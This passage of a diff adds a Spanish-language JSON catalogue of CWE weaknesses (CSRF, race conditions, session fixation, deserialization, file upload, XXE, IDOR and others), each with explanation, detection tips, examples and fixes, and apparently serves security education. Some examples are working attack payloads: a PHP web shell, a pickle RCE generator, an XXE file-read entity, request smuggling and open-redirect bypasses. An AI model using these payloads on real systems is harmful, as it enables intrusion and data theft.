+      "Tokens que no están ligados a la sesión: el token de tu cuenta vale para la de otro."
+    ],
+    "ejemplo": "<!-- Página del atacante -->\n<form action=\"https://banco.example/transferir\" method=\"POST\">\n  <input type=\"hidden\" name=\"destino\" value=\"cuenta-atacante\">\n  <input type=\"hidden\" name=\"importe\" value=\"1000\">\n</form>\n<script>document.forms[0].submit();</script>\n\n<!-- Funciona si la cookie de sesión es SameSite=None y no hay token -->",
+    "como_arreglarlo": [
+      "Usar tokens anti-CSRF ligados a la sesión en todas las acciones que cambian estado (los frameworks lo traen).",
+      "Configurar las cookies de sesión con SameSite=Lax o Strict.",
+      "No cambiar estado con peticiones GET.",
+      "Pedir reautenticación o confirmación en acciones sensibles (cambio de email o contraseña, pagos)."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-1021",
+      "CWE-79",
+      "CWE-862"
+    ]
+  },
+  {
+    "id": "CWE-362",
+    "nombre": "Condición de carrera",
+    "nombre_en": "Concurrent Execution using Shared Resource with Improper Synchronization",
+    "resumen": "Varias ejecuciones simultáneas acceden a un recurso compartido sin sincronizarse y el resultado depende del orden.",
+    "que_es": "El programa comprueba algo y luego actúa en función de ello, pero entre la comprobación y la acción otro hilo, proceso o petición puede cambiar el estado (TOCTOU, time-of-check to time-of-use). Pasa por no usar bloqueos, transacciones u operaciones atómicas. En web permite usar varias veces un cupón de un solo uso, retirar más dinero del que hay o saltarse límites enviando muchas peticiones a la vez. En sistemas locales permite cambiar un fichero por un enlace entre la comprobación y el uso, y escalar privilegios.",
+    "como_reconocerlo": [
+      "Operaciones de «un solo uso» o con límite: cupones, retiradas de saldo, votos, invitaciones, verificación de códigos.",
+      "Enviar 20-50 peticiones idénticas en paralelo (Burp Repeater «Send group in parallel», Turbo Intruder) y ver si se aplican varias.",
+      "En el código, lectura, comprobación y escritura separadas sin transacción ni bloqueo (SELECT y luego UPDATE).",
+      "En sistemas locales, programas privilegiados que comprueban un fichero (access, stat) y luego lo abren por la ruta."
+    ],
+    "ejemplo": "saldo = obtener_saldo(usuario)\nif saldo >= importe:\n    # Dos peticiones simultáneas pasan la comprobación antes\n    # de que ninguna llegue a descontar el saldo\n    actualizar_saldo(usuario, saldo - importe)\n    enviar_dinero(importe)\n\n# Prueba: 20 peticiones POST /retirar importe=100 a la vez con 100 de saldo",
+    "como_arreglarlo": [
+      "Hacer la comprobación y la modificación en una única operación atómica (UPDATE ... WHERE saldo >= importe).",
+      "Usar transacciones con el nivel de aislamiento adecuado o bloqueos (SELECT ... FOR UPDATE, mutex).",
+      "Usar restricciones únicas en la base de datos para operaciones de un solo uso.",
+      "En ficheros, trabajar con descriptores ya abiertos en lugar de volver a usar la ruta."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-367",
+      "CWE-59",
+      "CWE-400"
+    ]
+  },
+  {
+    "id": "CWE-384",
+    "nombre": "Fijación de sesión",
+    "nombre_en": "Session Fixation",
+    "resumen": "La aplicación mantiene el mismo identificador de sesión antes y después del login, y un atacante puede imponer uno que ya conoce.",
+    "que_es": "Si el servidor no genera un identificador de sesión nuevo al autenticar al usuario, un atacante puede conseguir un identificador válido, hacer que la víctima lo use (por un enlace, una cookie inyectada o un subdominio) y esperar a que inicie sesión. A partir de ese momento el identificador que conoce el atacante corresponde a una sesión autenticada. Es más frecuente en aplicaciones que aceptan el ID de sesión por URL o en las que se puede fijar una cookie desde un subdominio. El resultado es el secuestro de la cuenta de la víctima.",
+    "como_reconocerlo": [
+      "Apuntar el valor de la cookie de sesión antes del login y comprobar si cambia después.",
+      "Ver si la aplicación acepta el ID de sesión por URL (;jsessionid=, ?PHPSESSID=) o desde un parámetro.",
+      "Comprobar si un subdominio que controla el usuario puede fijar cookies para el dominio principal.",
+      "En el código, ausencia de session_regenerate_id(), request.getSession().invalidate() o equivalentes en el login."
+    ],
+    "ejemplo": "1. El atacante obtiene un identificador válido:  PHPSESSID=abc123\n2. Hace que la víctima lo use:\n   https://victima.example/login.php?PHPSESSID=abc123\n   (posible si session.use_only_cookies está desactivado)\n3. La víctima inicia sesión y el servidor mantiene abc123\n4. El atacante envía Cookie: PHPSESSID=abc123 y entra como la víctima",
+    "como_arreglarlo": [
+      "Generar un identificador de sesión nuevo al iniciar sesión y al cambiar de privilegios (session_regenerate_id(true)).",
+      "Aceptar el identificador de sesión solo por cookie, nunca por URL.",
+      "Usar cookies con Secure, HttpOnly, SameSite y, si es posible, el prefijo __Host-.",
+      "Invalidar la sesión anterior en el servidor al cerrar sesión."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-613",
+      "CWE-287",
+      "CWE-352"
+    ]
+  },
+  {
+    "id": "CWE-399",
+    "nombre": "Errores de gestión de recursos (categoría)",
+    "nombre_en": "Resource Management Errors",
+    "resumen": "Categoría antigua para fallos al reservar, usar o liberar recursos como memoria, ficheros o conexiones.",
+    "que_es": "Es una categoría amplia y antigua de MITRE que agrupa los fallos en la gestión de recursos: memoria que no se libera, uso de memoria ya liberada, agotamiento de recursos, ficheros o conexiones que no se cierran. NVD la usó mucho en CVE antiguos, sobre todo de denegación de servicio y de fallos de memoria en navegadores y servidores. MITRE no permite usarla para clasificar vulnerabilidades nuevas, por lo que hay que leer la descripción para identificar el fallo concreto. El impacto típico es la caída del servicio, aunque algunos casos (como el use after free) llegan a ejecución de código.",
+    "como_reconocerlo": [
+      "La descripción del CVE dice «memory leak», «resource exhaustion», «use-after-free» o «denial of service (memory consumption)».",
+      "El servicio va consumiendo memoria o descriptores hasta caer con cierto tipo de peticiones.",
+      "Fuzzing con ASan muestra heap-use-after-free o fugas de memoria (LeakSanitizer).",
+      "El parche añade una liberación, un límite o un cierre de recursos que faltaba."
+    ],
+    "ejemplo": "Descripción típica en NVD (CWE-399):\n«Fuga de memoria en Servidor X anterior a 1.8 permite a atacantes remotos causar\nuna denegación de servicio (consumo de memoria) mediante peticiones manipuladas»\n\nClasificación moderna: CWE-401 (fuga de memoria), CWE-400, CWE-770 o CWE-416.",
+    "como_arreglarlo": [
+      "Liberar los recursos en todos los caminos, incluidos los de error (with, try-with-resources, RAII).",
+      "Poner límites de tamaño, tiempo y número de recursos por cliente.",
+      "Monitorizar el consumo de memoria, conexiones y descriptores.",
+      "Al analizar el CVE, identificar el CWE concreto (CWE-400, CWE-401, CWE-416, CWE-770)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-400",
+      "CWE-416",
+      "CWE-770"
+    ]
+  },
+  {
+    "id": "CWE-400",
+    "nombre": "Consumo de recursos sin control",
+    "nombre_en": "Uncontrolled Resource Consumption",
+    "resumen": "El sistema no controla cuántos recursos (CPU, memoria, disco, conexiones) consume una petición y se puede agotar.",
+    "que_es": "El software no limita bien el uso de recursos que provoca una entrada externa, de forma que un atacante puede agotarlos con relativamente poco esfuerzo. Ejemplos: subidas sin límite de tamaño, consultas que devuelven millones de filas, ficheros comprimidos que se expanden a gigas (zip bombs), expresiones regulares lentas o conexiones que se mantienen abiertas indefinidamente. El resultado es una denegación de servicio: el servicio se ralentiza o se cae para todos los usuarios. Es una debilidad general; sus variantes concretas son CWE-770, CWE-776 o CWE-1333.",
+    "como_reconocerlo": [
+      "Peticiones que tardan mucho más de lo normal al aumentar un parámetro (tamaño de página, rango de fechas, profundidad).",
+      "Subidas o cuerpos de petición sin límite de tamaño.",
+      "Paginación que acepta valores enormes (?limit=1000000) o consultas GraphQL anidadas sin límite de profundidad.",
+      "Probar con cuidado y solo si el alcance permite pruebas de denegación de servicio."
+    ],
+    "ejemplo": "# Lee el cuerpo entero en memoria sin límite de tamaño\n@app.route('/api/importar', methods=['POST'])\ndef importar():\n    datos = request.get_data()\n    procesar(datos)\n\n$ curl -X POST --data-binary @fichero_de_10GB.bin https://victima.example/api/importar",
+    "como_arreglarlo": [
+      "Poner límites de tamaño, tiempo de ejecución y número de elementos en cada entrada.",
+      "Limitar la tasa de peticiones por cliente y por endpoint.",
+      "Usar procesamiento por trozos (streaming) en lugar de cargar todo en memoria.",
+      "Configurar límites en el servidor web, el proxy y el contenedor (memoria, CPU, conexiones)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-770",
+      "CWE-1333",
+      "CWE-776",
+      "CWE-399"
+    ]
+  },
+  {
+    "id": "CWE-416",
+    "nombre": "Uso después de liberar (use after free)",
+    "nombre_en": "Use After Free",
+    "resumen": "El programa usa memoria que ya ha liberado, lo que puede corromper datos o permitir ejecutar código.",
+    "que_es": "En C y C++, cuando se libera un bloque de memoria, cualquier puntero que siga apuntando a él queda «colgando». Si el programa lo vuelve a usar, accede a memoria que el gestor de memoria puede haber entregado ya a otro objeto. Un atacante que controle qué se reserva en ese hueco puede sustituir el objeto por datos suyos, por ejemplo con un puntero a función manipulado. Es una de las debilidades más explotadas en navegadores, núcleos de sistemas operativos y lectores de documentos, y suele llevar a ejecución remota de código.",
+    "como_reconocerlo": [
+      "Informes de AddressSanitizer de tipo heap-use-after-free durante fuzzing o pruebas.",
+      "Caídas que dependen del orden de operaciones (cerrar una pestaña, borrar un elemento mientras se usa, callbacks).",
+      "En el código, punteros que no se ponen a NULL tras free/delete, o varios propietarios del mismo objeto sin conteo de referencias.",
+      "En CTF de heap, programas con menús de reservar, liberar y editar donde editar sigue funcionando tras liberar."
+    ],
+    "ejemplo": "struct sesion *s = malloc(sizeof(struct sesion));\ns->callback = saludar;\nfree(s);                     // se libera, pero s sigue apuntando ahí\n\nchar *nombre = malloc(sizeof(struct sesion));   // el gestor reutiliza el hueco\nstrcpy(nombre, entrada_del_atacante);           // sobrescribe s->callback\n\ns->callback();               // salta a la dirección que ha puesto el atacante",
+    "como_arreglarlo": [
+      "Poner los punteros a NULL justo después de liberarlos y no compartir punteros sin una propiedad clara.",
+      "En C++, usar punteros inteligentes (std::unique_ptr, std::shared_ptr) y RAII.",
+      "Usar lenguajes seguros en memoria cuando sea posible (Rust, Go, Java).",
+      "Pasar fuzzing con ASan y activar mitigaciones del sistema (endurecimiento del heap, CFI)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-119",
+      "CWE-787",
+      "CWE-476",
+      "CWE-362"
+    ]
+  },
+  {
+    "id": "CWE-434",
+    "nombre": "Subida de ficheros peligrosos sin restricción",
+    "nombre_en": "Unrestricted Upload of File with Dangerous Type",
+    "resumen": "La aplicación permite subir ficheros de tipos peligrosos (por ejemplo .php o .jsp) que luego se pueden ejecutar o abrir.",
+    "que_es": "La funcionalidad de subida no comprueba bien qué tipo de fichero se sube o dónde se guarda. Si el atacante consigue subir un script de servidor (PHP, JSP, ASPX) a una carpeta accesible desde la web, solo tiene que visitarlo para ejecutarlo y obtener una webshell. Otras variantes son subir HTML o SVG con JavaScript (XSS almacenado), sobrescribir ficheros de configuración (.htaccess) o explotar el procesado del fichero (ImageMagick, parsers de documentos). Muchas validaciones se basan solo en la extensión o en el Content-Type, que controla el cliente.",
+    "como_reconocerlo": [
+      "Subir un fichero con extensión de script y comprobar si se guarda y dónde se publica.",
+      "Probar bypasses: doble extensión (shell.php.jpg), mayúsculas (.pHp), extensiones alternativas (.phtml, .php5, .phar), cambiar el Content-Type o añadir bytes mágicos GIF89a.",
+      "Subir .htaccess, SVG con <script> o HTML para ver si se sirven tal cual.",
+      "En el código, el nombre original del fichero usado para guardarlo, o validaciones solo en el navegador."
+    ],
+    "ejemplo": "<?php\n// Guarda el fichero con el nombre que manda el cliente, en una carpeta pública\nmove_uploaded_file($_FILES['f']['tmp_name'], 'uploads/' . $_FILES['f']['name']);\n?>\n\nContenido de shell.php subido:\n<?php system($_GET['c']); ?>\n\nGET /uploads/shell.php?c=id   → uid=33(www-data) ...",
+    "como_arreglarlo": [
+      "Validar el tipo con una lista de extensiones permitidas y comprobar el contenido real del fichero.",
+      "Renombrar los ficheros con un nombre aleatorio generado en el servidor y sin la extensión original.",
+      "Guardarlos fuera de la raíz web o en un dominio o almacenamiento separado, sin permisos de ejecución.",
+      "Servirlos con Content-Disposition: attachment y X-Content-Type-Options: nosniff, y limitar el tamaño."
+    ],
+    "owasp": "A04:2021 – Diseño inseguro",
+    "relacionados": [
+      "CWE-22",
+      "CWE-98",
+      "CWE-94",
+      "CWE-79"
+    ]
+  },
+  {
+    "id": "CWE-444",
+    "nombre": "HTTP request smuggling",
+    "nombre_en": "Inconsistent Interpretation of HTTP Requests",
+    "resumen": "Un proxy y el servidor de detrás interpretan de forma distinta dónde acaba una petición HTTP, y se pueden «colar» peticiones.",
+    "que_es": "Cuando hay varios componentes encadenados (CDN, balanceador, proxy inverso y servidor), cada uno decide dónde termina una petición mirando Content-Length o Transfer-Encoding. Si discrepan, el atacante puede enviar una petición que el primero ve como una sola y el segundo como dos, de modo que una parte queda pegada al principio de la siguiente petición, que puede ser de otro usuario. Variantes típicas: CL.TE, TE.CL, TE.TE y las de HTTP/2 a HTTP/1 (H2.CL, H2.TE). Permite saltarse controles del proxy, robar peticiones de otros usuarios con sus cookies o envenenar la caché.",
+    "como_reconocerlo": [
+      "Infraestructuras con varios saltos HTTP (CDN + balanceador + servidor) y conexiones reutilizadas con el backend.",
+      "Usar HTTP Request Smuggler de Burp o pruebas de tiempo con peticiones que tienen Content-Length y Transfer-Encoding a la vez.",
+      "Respuestas inesperadas (404 o 405 raros) en peticiones normales tras enviar una manipulada.",
+      "Cabeceras Transfer-Encoding ofuscadas (Transfer-Encoding: xchunked, espacios, tabuladores) que un componente acepta y otro no."
+    ],
+    "ejemplo": "POST / HTTP/1.1\nHost: victima.example\nContent-Length: 13\nTransfer-Encoding: chunked\n\n0\n\nSMUGGLED\n\n(CL.TE, saltos de línea CRLF: el proxy usa Content-Length y reenvía los 13 bytes;\nel servidor usa chunked, termina en el «0» y deja «SMUGGLED» como inicio\nde la siguiente petición en esa conexión)",
+    "como_arreglarlo": [
+      "Hacer que el proxy normalice las peticiones y rechace las ambiguas (Content-Length y Transfer-Encoding a la vez, cabeceras malformadas).",
+      "Usar HTTP/2 de extremo a extremo hasta el backend cuando sea posible.",
+      "Mantener actualizados proxies, CDN y servidores, que corrigen a menudo estas discrepancias.",
+      "Si no se puede corregir, desactivar la reutilización de conexiones con el backend."
+    ],
+    "owasp": "A04:2021 – Diseño inseguro",
+    "relacionados": [
+      "CWE-113",
+      "CWE-74",
+      "CWE-288"
+    ]
+  },
+  {
+    "id": "CWE-476",
+    "nombre": "Desreferencia de puntero nulo",
+    "nombre_en": "NULL Pointer Dereference",
+    "resumen": "El programa usa un puntero que vale NULL y se cae al intentar acceder a esa dirección.",
+    "que_es": "Una función devuelve NULL para indicar un error o que algo no existe, y el código que la llama usa el resultado sin comprobarlo. Al acceder a la dirección cero (o cercana), el programa se cae. En aplicaciones de usuario el impacto suele ser una denegación de servicio, por ejemplo tirar un servidor con un paquete manipulado. En núcleos de sistemas operativos antiguos, donde un usuario podía mapear la página cero, llegaba a permitir escalar privilegios.",
+    "como_reconocerlo": [
+      "Caídas reproducibles con segfault en la dirección 0x0 o cercana al enviar entradas incompletas o inesperadas.",
+      "Mensajes como NullPointerException o «null pointer dereference» en logs y sanitizers.",
+      "En el código, resultados de malloc, fopen, búsquedas o parsers que se usan sin comprobar si son NULL.",
+      "Fuzzing de protocolos con campos opcionales omitidos."
+    ],
+    "ejemplo": "struct usuario *u = buscar_usuario(nombre);   // NULL si no existe\nprintf(\"%s\\n\", u->email);                    // se cae si el usuario no existe\n\n$ ./servidor\n# El atacante pide un usuario inexistente y el proceso termina:\nSegmentation fault (core dumped)",
+    "como_arreglarlo": [
+      "Comprobar siempre los valores de retorno que pueden ser NULL antes de usarlos.",
+      "Usar tipos opcionales o anotaciones de nulabilidad (Optional, tipos anulables de Kotlin o C#).",
+      "Activar análisis estático (clang-tidy, Coverity, compiladores con -fanalyzer).",
+      "Diseñar el servicio para reiniciarse y aislar caídas (supervisión, procesos separados)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-754",
+      "CWE-416",
+      "CWE-400"
+    ]
+  },
+  {
+    "id": "CWE-502",
+    "nombre": "Deserialización de datos no confiables",
+    "nombre_en": "Deserialization of Untrusted Data",
+    "resumen": "La aplicación reconstruye objetos a partir de datos que controla el atacante, lo que puede llevar a ejecución de código.",
+    "que_es": "Muchos lenguajes permiten convertir objetos en bytes y volver a reconstruirlos (pickle en Python, ObjectInputStream en Java, unserialize en PHP, BinaryFormatter en .NET, Marshal en Ruby). Si la aplicación deserializa datos que vienen del usuario (cookies, parámetros, mensajes de cola), el atacante puede elegir qué clases se instancian y con qué valores. Encadenando clases existentes en la aplicación o sus bibliotecas («gadget chains») consigue ejecutar código durante la propia deserialización. Es una de las vías más habituales de RCE en aplicaciones Java y .NET.",
+    "como_reconocerlo": [
+      "Datos con firmas típicas: rO0AB o AC ED 00 05 (Java), O:8:\"Usuario\" o a:2:{ (PHP), gASV (pickle en base64), AAEAAAD///// (.NET).",
+      "Cookies, campos ocultos (ViewState) o parámetros en base64 que contienen objetos serializados.",
+      "Probar cadenas generadas con ysoserial, ysoserial.net o phpggc y confirmar con DNS o retardos.",
+      "En el código, pickle.loads, yaml.load sin SafeLoader, ObjectInputStream.readObject, unserialize o BinaryFormatter sobre datos externos."
+    ],
+    "ejemplo": "# Servidor: confía en la cookie de sesión serializada\ndatos = pickle.loads(base64.b64decode(request.cookies['sesion']))\n\n# Atacante: un objeto que ejecuta un comando al deserializarse\nimport os, pickle, base64\nclass RCE:\n    def __reduce__(self):\n        return (os.system, ('id',))\nprint(base64.b64encode(pickle.dumps(RCE())).decode())",
+    "como_arreglarlo": [
+      "No deserializar datos no confiables con formatos nativos; usar formatos de datos simples (JSON) con validación de esquema.",
+      "Si no hay más remedio, firmar los datos (HMAC) y verificar la firma antes de deserializar.",
+      "Restringir las clases permitidas (filtros de deserialización de Java, listas de permitidos).",
+      "Usar cargadores seguros (yaml.safe_load) y mantener las bibliotecas actualizadas para reducir gadgets."
+    ],
+    "owasp": "A08:2021 – Fallos en la integridad del software y de los datos",
+    "relacionados": [
+      "CWE-94",
+      "CWE-915",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-521",
+    "nombre": "Requisitos de contraseña débiles",
+    "nombre_en": "Weak Password Requirements",
+    "resumen": "El sistema permite contraseñas cortas, comunes o fáciles de adivinar.",
+    "que_es": "La política de contraseñas no exige una longitud mínima razonable ni impide contraseñas habituales como 123456, password o el propio nombre de usuario. También entra aquí que los dispositivos vengan con contraseñas por defecto que el usuario no está obligado a cambiar. Con esto, los ataques de diccionario y de credential stuffing (probar contraseñas filtradas de otros servicios) tienen muchas más posibilidades. El atacante acaba entrando en cuentas reales, a veces de administradores.",
+    "como_reconocerlo": [
+      "Registrarse o cambiar la contraseña con valores como 1, 1234, password o igual al usuario y ver si se aceptan.",
+      "Comprobar si hay longitud mínima, si se compara con listas de contraseñas filtradas y si se acepta la contraseña por defecto.",
+      "Revisar si la política se aplica solo en el navegador y no en el servidor.",
+      "En dispositivos, credenciales por defecto (admin/admin) que no se obligan a cambiar en el primer arranque."
+    ],
+    "ejemplo": "Política aceptada por el servidor: mínimo 4 caracteres, sin más comprobaciones\n\nPOST /registro\nusuario=ana&password=1234      → 201 Created\n\nPOST /perfil/password\npassword=ana                   → 200 OK (igual al nombre de usuario)",
+    "como_arreglarlo": [
+      "Exigir una longitud mínima de al menos 8 caracteres (mejor 12 o más) y permitir contraseñas largas.",
+      "Rechazar contraseñas comunes o filtradas (por ejemplo, con la API k-anonymity de Have I Been Pwned).",
+      "Obligar a cambiar las credenciales por defecto en el primer uso.",
+      "Ofrecer o exigir autenticación multifactor en cuentas sensibles."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-307",
+      "CWE-287",
+      "CWE-798"
+    ]
+  },
+  {
+    "id": "CWE-532",
+    "nombre": "Información sensible en ficheros de log",
+    "nombre_en": "Insertion of Sensitive Information into Log File",
+    "resumen": "La aplicación escribe en los logs contraseñas, tokens o datos personales que no deberían quedar guardados.",
+    "que_es": "Al registrar eventos para depurar o auditar, el código guarda información sensible: contraseñas, cabeceras Authorization, cookies de sesión, claves de API, números de tarjeta o datos personales. Los logs suelen tener menos protección que la base de datos, se copian a sistemas centralizados y los leen más personas. Si un atacante consigue leerlos (por un path traversal, un panel de logs expuesto o un acceso interno), obtiene credenciales listas para usar. En dispositivos móviles, los logs del sistema a veces los leen otras apps.",
+    "como_reconocerlo": [
+      "Revisar los logs de la aplicación tras hacer login, cambiar la contraseña o hacer pagos.",
+      "Buscar en el código llamadas a logger que incluyan request, headers, password, token o el objeto usuario completo.",
+      "Paneles de logs accesibles (Kibana, Graylog, /logs, /actuator/logfile) sin autenticación.",
+      "En Android, adb logcat mostrando tokens o datos personales."
+    ],
+    "ejemplo": "logger.info(f'Login de {usuario} con contraseña {password}')\nlogger.debug(f'Petición recibida: {request.headers}')   # incluye Authorization y Cookie\n\n# Resultado en /var/log/app.log:\nINFO Login de ana con contraseña Verano2024!\nDEBUG Petición recibida: {'Authorization': 'Bearer eyJhbGciOi...', ...}",
+    "como_arreglarlo": [
+      "No registrar nunca contraseñas, tokens ni secretos; registrar solo identificadores.",
+      "Aplicar filtros de enmascarado en el sistema de logs para campos sensibles conocidos.",
+      "Proteger el acceso a los logs y definir cuánto tiempo se conservan.",
+      "Desactivar el nivel de depuración en producción."
+    ],
+    "owasp": "A09:2021 – Fallos en el registro y la monitorización de seguridad",
+    "relacionados": [
+      "CWE-200",
+      "CWE-209",
+      "CWE-798"
+    ]
+  },
+  {
+    "id": "CWE-601",
+    "nombre": "Redirección abierta (open redirect)",
+    "nombre_en": "URL Redirection to Untrusted Site",
+    "resumen": "La aplicación redirige a una URL que controla el usuario, y se puede usar para mandar a la víctima a una web maliciosa.",
+    "que_es": "Muchas webs redirigen tras el login o al pulsar un enlace usando un parámetro (?next=, ?url=, ?redirect=). Si no se comprueba el destino, un atacante puede crear un enlace con el dominio legítimo que acaba en su propia web, lo que hace el phishing mucho más creíble. Por sí sola tiene impacto moderado, pero en bug bounty se valora sobre todo porque se encadena: robo de tokens OAuth cuando el redirect_uri lo permite, saltarse listas de permitidos en un SSRF o llegar a XSS con javascript:. Pasa por validar el destino con comprobaciones débiles (startswith, contiene el dominio).",
+    "como_reconocerlo": [
+      "Parámetros como next, url, redirect, return, returnTo, continue, dest, goto, callback.",
+      "Probar dominios externos y bypasses: //atacante.example, /\\atacante.example, https:atacante.example, victima.example.atacante.example, victima.example@atacante.example.",
+      "Probar javascript:alert(1) cuando la redirección se hace desde JavaScript (location = parametro).",
+      "Revisar flujos OAuth y SSO, donde una redirección abierta puede filtrar el código o el token."
+    ],
+    "ejemplo": "# Flask\n@app.route('/login')\ndef login():\n    ...\n    return redirect(request.args['next'])\n\nEnlace del atacante:\nhttps://banco.example/login?next=https://banco-example.atacante.com/login\n\nBypasses frente a filtros débiles:\n?next=//atacante.example\n?next=https://banco.example@atacante.example",
+    "como_arreglarlo": [
+      "Redirigir solo a rutas relativas propias, o a destinos de una lista de permitidos.",
+      "Usar identificadores en lugar de URL (?destino=perfil → /perfil).",
+      "Parsear la URL con una biblioteca y comparar el host exacto, no con startswith ni contains.",
+      "Si hay que salir del sitio, mostrar una página intermedia que avise al usuario."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-918",
+      "CWE-79",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-611",
+    "nombre": "XML External Entity (XXE)",
+    "nombre_en": "Improper Restriction of XML External Entity Reference",
+    "resumen": "El parser XML resuelve entidades externas, lo que permite leer ficheros del servidor o hacer peticiones internas.",
+    "que_es": "XML permite definir entidades en el DTD que apuntan a recursos externos (ficheros o URL). Si la aplicación procesa XML del usuario con un parser que resuelve esas entidades, el atacante puede hacer que el servidor lea ficheros locales y los incluya en la respuesta, o que haga peticiones a la red interna (SSRF). Aparece en APIs SOAP, subidas de ficheros que por dentro son XML (DOCX, XLSX, SVG) y en integraciones antiguas. Si la respuesta no se muestra, se puede sacar la información por canales externos (XXE out-of-band).",
+    "como_reconocerlo": [
+      "Endpoints que aceptan XML, o JSON que también acepta XML al cambiar el Content-Type a application/xml.",
+      "Subidas de SVG, DOCX, XLSX o ficheros de configuración XML.",
+      "Probar una entidad externa hacia file:///etc/passwd o hacia un dominio propio (Burp Collaborator) para detectar resolución.",
+      "En el código, parsers sin desactivar DTD ni entidades externas (DocumentBuilderFactory, XMLReader, libxml con LIBXML_NOENT)."
+    ],
+    "ejemplo": "POST /api/pedido\nContent-Type: application/xml\n\n<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<pedido><producto>&xxe;</producto></pedido>\n\nRespuesta: Producto no encontrado: root:x:0:0:root:/root:/bin/bash ...",
+    "como_arreglarlo": [
+      "Desactivar los DTD y las entidades externas en el parser (por ejemplo, disallow-doctype-decl en Java).",
+      "En Python, usar defusedxml en lugar de los parsers estándar para datos no confiables.",
+      "Usar formatos más simples como JSON cuando sea posible.",
+      "Actualizar las bibliotecas XML y validar con esquemas sin resolver recursos externos."
+    ],
+    "owasp": "A05:2021 – Configuración de seguridad incorrecta",
+    "relacionados": [
+      "CWE-776",
+      "CWE-918",
+      "CWE-200",
+      "CWE-19"
+    ]
+  },
+  {
+    "id": "CWE-613",
+    "nombre": "Expiración de sesión insuficiente",
+    "nombre_en": "DEPRECATED: Insufficient Session Expiration",
+    "resumen": "Las sesiones o tokens siguen siendo válidos demasiado tiempo, incluso después de cerrar sesión.",
+    "que_es": "La aplicación no invalida bien las sesiones: no caducan por inactividad, duran semanas o meses, o el cierre de sesión solo borra la cookie en el navegador mientras la sesión sigue viva en el servidor. Un atacante que robe un identificador de sesión o un token (por XSS, en un log o en un ordenador compartido) puede seguir usándolo mucho después. Lo mismo pasa con tokens de recuperación de contraseña que no caducan. MITRE ha marcado esta entrada como obsoleta en la versión 5.1 por ser poco precisa y recomienda CWE-1462 (gestión incorrecta de sesiones) y sus derivadas, pero sigue apareciendo en muchos CVE.",
+    "como_reconocerlo": [
+      "Cerrar sesión, reenviar una petición antigua con la cookie o el token anteriores y ver si sigue funcionando.",
+      "Revisar la caducidad de cookies (Expires, Max-Age) y de los JWT (claim exp).",
+      "Cambiar la contraseña y comprobar si las demás sesiones abiertas siguen activas.",
+      "Usar un enlace de recuperación de contraseña días después, o dos veces."
+    ],
+    "ejemplo": "POST /logout\n→ Set-Cookie: sid=; Max-Age=0      (solo borra la cookie en el navegador)\n\nReenviando la cookie antigua:\nGET /perfil\nCookie: sid=8f2c91d0...\n→ 200 OK, la sesión sigue viva en el servidor",
+    "como_arreglarlo": [
+      "Invalidar la sesión en el servidor al cerrar sesión y al cambiar la contraseña.",
+      "Definir caducidad por inactividad y una duración máxima absoluta.",
+      "Usar tokens de acceso de vida corta con renovación controlada y posibilidad de revocarlos.",
+      "Hacer que los tokens de recuperación caduquen pronto y sean de un solo uso."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-384",
+      "CWE-287",
+      "CWE-1462"
+    ]
+  },
+  {
+    "id": "CWE-639",
+    "nombre": "IDOR (bypass de autorización con clave controlada por el usuario)",
+    "nombre_en": "Authorization Bypass Through User-Controlled Key",
+    "resumen": "Cambiando un identificador en la petición se accede a datos o acciones de otros usuarios.",
+    "que_es": "La aplicación usa un identificador que viene del cliente (id de pedido, de factura, de usuario) para buscar un recurso, pero no comprueba que ese recurso pertenece al usuario que lo pide. Basta con cambiar el número o el identificador para ver, modificar o borrar datos ajenos. Es lo que en bug bounty se conoce como IDOR y es de los hallazgos más frecuentes en APIs. Usar UUID dificulta adivinar los identificadores, pero no arregla el fallo si se filtran en otro sitio.",
+    "como_reconocerlo": [
+      "Crear dos cuentas y usar los identificadores de una con la sesión de la otra (Burp con la extensión Autorize ayuda).",
+      "Probar en todos los métodos: ver (GET), editar (PUT/PATCH), borrar (DELETE) y también en exportaciones y descargas.",
+      "Buscar identificadores en rutas, parámetros, cuerpos JSON, cabeceras y cookies; probar ids secuenciales, codificados en base64 o arrays [1,2].",
+      "En el código, búsquedas por id sin filtrar por el usuario de la sesión."
+    ],
+    "ejemplo": "GET /api/pedidos/1001      (mi pedido)           → 200 OK\nGET /api/pedidos/1002      (pedido de otro)      → 200 OK con su dirección y teléfono\n\n# Código vulnerable\npedido = Pedido.query.get(id)\n# Lo correcto:\npedido = Pedido.query.filter_by(id=id, usuario_id=usuario_actual.id).first_or_404()",
+    "como_arreglarlo": [
+      "Comprobar en el servidor, en cada petición, que el recurso pertenece al usuario o que este tiene permiso sobre él.",
+      "Buscar los recursos siempre filtrando por el usuario de la sesión, no solo por el id.",
+      "Centralizar la autorización (políticas o middleware) en lugar de repetirla en cada controlador.",
+      "Usar identificadores no predecibles como defensa adicional, no como única medida."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-863",
+      "CWE-862",
+      "CWE-284",
+      "CWE-200"
+    ]
+  },
+  {
+    "id": "CWE-732",
+    "nombre": "Permisos incorrectos en recurso crítico",
+    "nombre_en": "Incorrect Permission Assignment for Critical Resource",
+    "resumen": "Un fichero, directorio, servicio o clave tiene permisos que dejan leerlo o modificarlo a usuarios que no deberían.",
